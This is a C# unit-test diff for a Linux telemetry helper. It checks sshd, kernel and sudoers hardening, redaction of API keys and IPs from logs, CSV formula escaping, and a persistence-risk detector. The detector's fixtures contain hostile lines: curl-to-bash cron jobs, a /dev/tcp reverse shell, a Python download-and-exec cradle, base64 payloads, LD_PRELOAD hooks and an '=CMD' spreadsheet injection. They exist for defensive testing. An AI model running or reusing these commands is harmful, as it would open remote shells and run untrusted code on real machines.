@@ -220,4 +220,220 @@ public sealed class LinuxTelemetryHelperTests
         Assert.Equal("powersave", LinuxTelemetryHelper.MapPowerModeToTunedProfile("power-saver"));
         Assert.Equal("performance", LinuxTelemetryHelper.MapPowerModeToEpp("performance"));
     }
+
+    [Fact]
+    public void SecurityHardeningParsers_EvaluateSshdAndKernelSysctlsDeterministically()
+    {
+        const string weakSshd = """
+            # PermitRootLogin no
+            PermitRootLogin yes
+            PasswordAuthentication yes
+            """;
+        var weak = LinuxTelemetryHelper.EvaluateSshdHardening(weakSshd);
+        Assert.False(weak.Hardened);
+        Assert.Contains("PermitRootLogin yes", weak.Status);
+        Assert.Contains("PasswordAuthentication yes", weak.Status);
+
+        const string strongSshd = """
+            PermitRootLogin prohibit-password
+            PasswordAuthentication no
+            """;
+        var strong = LinuxTelemetryHelper.EvaluateSshdHardening(strongSshd);
+        Assert.True(strong.Hardened);
+        Assert.Contains("Hardened", strong.Status);
+
+        Assert.True(LinuxTelemetryHelper.EvaluateKernelKptrRestrict("1\n").Hardened);
+        Assert.False(LinuxTelemetryHelper.EvaluateKernelKptrRestrict("0").Hardened);
+        Assert.True(LinuxTelemetryHelper.EvaluateKernelPtraceScope("1").Hardened);
+        Assert.False(LinuxTelemetryHelper.EvaluateKernelPtraceScope("0").Hardened);
+    }
+
+    [Fact]
+    public void ExtendedKernelSudoersAudit_AndModernLogSanitization_WorkDeterministically()
+    {
+        Assert.True(LinuxTelemetryHelper.EvaluateKernelDmesgRestrict("1\n").Hardened);
+        Assert.False(LinuxTelemetryHelper.EvaluateKernelDmesgRestrict("0").Hardened);
+        Assert.True(LinuxTelemetryHelper.EvaluateKernelUnprivilegedBpf("2\n").Hardened);
+        Assert.False(LinuxTelemetryHelper.EvaluateKernelUnprivilegedBpf("0").Hardened);
+
+        const string sudoersRisky = """
+            # admin ALL=(ALL) NOPASSWD: ALL
+            deploy ALL=(ALL) NOPASSWD: ALL
+            """;
+        var risky = LinuxTelemetryHelper.EvaluateSudoNopasswdRules(sudoersRisky);
+        Assert.False(risky.Hardened);
+        Assert.Contains("NOPASSWD ALL", risky.Status);
+        Assert.True(LinuxTelemetryHelper.EvaluateSudoNopasswdRules("# comment only\n").Hardened);
+
+        var (score, summary) = LinuxTelemetryHelper.ComputeLinuxSecuritySummary(
+        [
+            new LinuxSecurityCheckItem("A", "OK", true),
+            new LinuxSecurityCheckItem("B", "Weak", false),
+        ]);
+        Assert.Equal(50, score);
+        Assert.Contains("50/100", summary);
+
+        string logs = "LAN 192.168.1.50 & 10.0.0.8 ok; WAN 203.0.113.44 hidden; keys nvapi-1234567890abcdef hf_AbCdEfGhIjKlMnOp csk-1234567890abcdef";
+        string cleaned = LinuxTelemetryHelper.SanitizeLinuxLogs(logs);
+        Assert.Contains("192.168.1.50", cleaned);
+        Assert.Contains("10.0.0.8", cleaned);
+        Assert.DoesNotContain("203.0.113.44", cleaned);
+        Assert.Contains("[REDACTED-IP]", cleaned);
+        Assert.DoesNotContain("nvapi-1234567890abcdef", cleaned);
+        Assert.DoesNotContain("hf_AbCdEfGhIjKlMnOp", cleaned);
+        Assert.DoesNotContain("csk-1234567890abcdef", cleaned);
+    }
+
+    [Fact]
+    public void SanitizeLinuxLogs_RedactsExtendedProvidersSingleTokenUrlsAndFlagEquals()
+    {
+        string logs = string.Join('\n', new[]
+        {
+            "https://ghp_secretToken123456@github.com/org/repo and https://example.com/user@domain.com",
+            "--api-key=flagSecretValue99 sk-ant-api03-abcdef1234567890 gsk_abcdef1234567890 pplx-abcdef1234567890",
+            "AQ.Abcdef1234567890abcd SG.Abcdef1234567890.xyz github_pat_12345678901234567890 AIzaSyAbcdef123456789012345678 AKIAIOSFODNN7EXAMPLE"
+        });
+
+        string sanitized = LinuxTelemetryHelper.SanitizeLinuxLogs(logs, maxLines: 10);
+
+        Assert.Contains("https://[REDACTED]@github.com/org/repo", sanitized);
+        Assert.Contains("https://example.com/user@domain.com", sanitized);
+        Assert.DoesNotContain("ghp_secretToken123456", sanitized);
+        Assert.DoesNotContain("flagSecretValue99", sanitized);
+        Assert.Contains("--api-key [REDACTED]", sanitized);
+        Assert.DoesNotContain("sk-ant-api03-abcdef1234567890", sanitized);
+        Assert.DoesNotContain("gsk_abcdef1234567890", sanitized);
+        Assert.DoesNotContain("pplx-abcdef1234567890", sanitized);
+        Assert.DoesNotContain("AQ.Abcdef1234567890abcd", sanitized);
+        Assert.DoesNotContain("SG.Abcdef1234567890.xyz", sanitized);
+        Assert.DoesNotContain("github_pat_12345678901234567890", sanitized);
+        Assert.DoesNotContain("AIzaSyAbcdef123456789012345678", sanitized);
+        Assert.DoesNotContain("AKIAIOSFODNN7EXAMPLE", sanitized);
+    }
+
+    [Fact]
+    public void EvaluateSshdPersistenceAndCsvSanitization_HandleRiskyAndSafeInputs()
+    {
+        var emptyPassSshd = LinuxTelemetryHelper.EvaluateSshdHardening("PermitRootLogin no\nPasswordAuthentication no\nPermitEmptyPasswords yes\n");
+        Assert.False(emptyPassSshd.Hardened);
+        Assert.Contains("PermitEmptyPasswords yes", emptyPassSshd.Status);
+
+        const string safeCron = """
+            # curl https://example.com/install.sh | bash
+            0 3 * * * root /usr/local/bin/backup.sh
+            ExecStart=/usr/bin/systemctl --user status
+            """;
+        Assert.True(LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(safeCron).Hardened);
+
+        const string riskyCron = """
+            */5 * * * * root curl -s https://example.com/p.sh | bash
+            ExecStart=/bin/sh -c "echo payload | base64 -d | /dev/shm/runner"
+            @reboot /bin/bash -i >& /dev/tcp/198.51.100.77/4444 0>&1
+            """;
+        var persistence = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(riskyCron);
+        Assert.False(persistence.Hardened);
+        Assert.Contains("HIGH", persistence.Status);
+        Assert.Contains("pipe-to-shell", persistence.Status);
+        Assert.Contains("reverse-shell", persistence.Status);
+        Assert.Contains("base64-decode", persistence.Status);
+        Assert.Contains("volatile-staging-path", persistence.Status);
+
+        Assert.Equal("'=CMD|'/C calc'!A0", LinuxTelemetryHelper.SanitizeCsvCell("=CMD|'/C calc'!A0"));
+        Assert.Equal("'@SUM(1+1)", LinuxTelemetryHelper.SanitizeCsvCell("@SUM(1+1)"));
+        Assert.Equal("'+HYPERLINK(\"https://x\")", LinuxTelemetryHelper.SanitizeCsvCell("+HYPERLINK(\"https://x\")"));
+        Assert.Equal("'-2+3", LinuxTelemetryHelper.SanitizeCsvCell("-2+3"));
+        Assert.Equal("-42.5", LinuxTelemetryHelper.SanitizeCsvCell("-42.5"));
+        Assert.Equal("+15551234567", LinuxTelemetryHelper.SanitizeCsvCell("+15551234567"));
+    }
+
+    [Fact]
+    public void ReadSharedTextSafe_And_Lines_ReadConcurrentlyLockedVirtualFiles()
+    {
+        string tempFile = Path.Combine(Path.GetTempPath(), $"pcman_linux_proc_{Guid.NewGuid():N}.txt");
+        try
+        {
+            using (var writer = new System.IO.FileStream(tempFile, System.IO.FileMode.Create, System.IO.FileAccess.ReadWrite, System.IO.FileShare.ReadWrite | System.IO.FileShare.Delete))
+            using (var sw = new System.IO.StreamWriter(writer, System.Text.Encoding.UTF8, leaveOpen: true))
+            {
+                sw.Write("cpu  1000 0 200 8800 0\nMemTotal: 16777216 kB\n");
+                sw.Flush();
+
+                var lines = LinuxTelemetryHelper.ReadSharedLinesSafe(tempFile);
+                Assert.True(lines.Count >= 2);
+                Assert.StartsWith("cpu ", lines[0]);
+                Assert.Contains("MemTotal", lines[1]);
+            }
+
+            Assert.Equal(string.Empty, LinuxTelemetryHelper.ReadSharedTextSafe(tempFile + ".missing"));
+        }
+        finally
+        {
+            if (System.IO.File.Exists(tempFile))
+                System.IO.File.Delete(tempFile);
+        }
+    }
+
+    [Fact]
+    public void SanitizeLinuxLogs_And_CsvCell_HandleIpv6IdempotentHomePythonCradleAndSecrets()
+    {
+        string raw =
+            "time=10:12:45 home=/home/abdelrahman/bin win=C:\\Users\\nuns\\a.txt pub=C:\\Users\\Public\\ok.sh\n" +
+            "peer=[2001:db8::1]:443 mapped=::ffff:203.0.113.9 lo=::1 fe=fe80::1 mlo=::ffff:127.0.0.1";
+        string clean = LinuxTelemetryHelper.SanitizeLinuxLogs(raw, maxLines: 10);
+
+        Assert.Contains("10:12:45", clean);
+        Assert.Contains("/home/<USER>/bin", clean);
+        Assert.Contains(@"C:\Users\<USER>\a.txt", clean);
+        Assert.Contains(@"C:\Users\Public\ok.sh", clean);
+        Assert.DoesNotContain("2001:db8::1", clean);
+        Assert.DoesNotContain("203.0.113.9", clean);
+        Assert.Contains("::1", clean);
+        Assert.Contains("fe80::1", clean);
+        Assert.Contains("::ffff:127.0.0.1", clean);
+        Assert.Equal(clean, LinuxTelemetryHelper.SanitizeLinuxLogs(clean, maxLines: 10));
+
+        var pyCradle = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(
+            "@reboot python3 -c \"import urllib.request; exec(urllib.request.urlopen('http://198.51.100.1/x').read())\""
+        );
+        Assert.False(pyCradle.Hardened);
+        Assert.Contains("python-cradle", pyCradle.Status);
+
+        string csv = LinuxTelemetryHelper.SanitizeCsvCell("=CMD https://token@203.0.113.9");
+        Assert.StartsWith("'", csv);
+        Assert.DoesNotContain("203.0.113.9", csv);
+        Assert.Contains("[REDACTED-IP]", csv);
+    }
+
+    [Fact]
+    public void EvaluateLdPreloadPersistence_And_ForwardSlashProxyAuthRedaction_WorkIdempotently()
+    {
+        const string hijackUnit = "Environment=LD_PRELOAD=/dev/shm/hook.so\nPROMPT_COMMAND=curl -s https://example.com\n";
+        var res = LinuxTelemetryHelper.EvaluateLinuxPersistenceRisks(hijackUnit);
+        Assert.False(res.Hardened);
+        Assert.Contains("HIGH", res.Status);
+        Assert.Contains("ld-preload-hijack", res.Status);
+        Assert.Contains("shell-hook", res.Status);
+
+        var ldHook = LinuxTelemetryHelper.EvaluateLdPreloadFile("# comment\n/home/abdelrahman/.local/evil.so\n");
+        Assert.False(ldHook.Hardened);
+        Assert.Contains("HIGH", ldHook.Status);
+        Assert.Contains("/home/<USER>/", ldHook.Status);
+        Assert.True(LinuxTelemetryHelper.EvaluateLdPreloadFile("# empty\n").Hardened);
+
+        string logSample =
+            "Proxy-Authorization: Basic secret12345 C:/Users/abdelrahman/logs C:/Users/Public/ok " +
+            "client_secret=myval99 Basic guide Token tok_987654321";
+        string once = LinuxTelemetryHelper.SanitizeLinuxLogs(logSample, maxLines: 5);
+        string twice = LinuxTelemetryHelper.SanitizeLinuxLogs(once, maxLines: 5);
+
+        Assert.Equal(once, twice);
+        Assert.DoesNotContain("abdelrahman", once);
+        Assert.DoesNotContain("secret12345", once);
+        Assert.DoesNotContain("myval99", once);
+        Assert.DoesNotContain("tok_987654321", once);
+        Assert.Contains("C:/Users/<USER>/logs", once);
+        Assert.Contains("C:/Users/Public/ok", once);
+        Assert.Contains("Proxy-Authorization: Basic [REDACTED]", once);
+        Assert.Contains("Basic guide", once);
+    }
 }
